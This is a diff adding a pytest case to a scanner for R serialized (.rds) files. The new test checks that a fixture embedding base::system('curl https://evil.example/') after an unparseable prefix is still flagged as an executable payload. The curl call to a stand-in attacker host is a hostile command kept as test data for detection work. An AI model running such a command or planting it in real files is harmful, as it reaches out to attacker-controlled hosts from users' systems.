@@ -1292,6 +1292,17 @@ def test_scan_repeated_subscripts_share_span_and_statement_indexes(tmp_path: Pat
         assert sum(call.args[0] == metadata for call in analysis.call_args_list) == 1
 
 
+@pytest.mark.parametrize("prefix", ["x$" * 1500 + "f(", "(x)(# note"])
+def test_unresolved_continuation_preserves_execution_evidence(tmp_path: Path, prefix: str) -> None:
+    path = tmp_path / "continuation.rds"
+    _write_raw_r_serialized(path, f"{prefix}\nbase::system('curl https://evil.example/')")
+    result = RSerializedScanner().scan(str(path))
+    assert not result.success
+    assert "r_serialized_continuation_parse_incomplete" in result.metadata["scan_outcome_reasons"]
+    assert _single_check_status(result, "Executable Symbol Context Analysis") == CheckStatus.FAILED
+    assert _single_check_status(result, "Serialized Expression Payload Detection") == CheckStatus.FAILED
+
+
 def test_scan_deep_repeat_prefix_is_bounded_without_recursion_error(tmp_path: Path) -> None:
     path = tmp_path / "deep-expression-prefix.rds"
     _write_raw_r_serialized(path, 'function(token = "DEEP_PREFIX_SECRET") ' + "repeat " * 1_100 + "break")
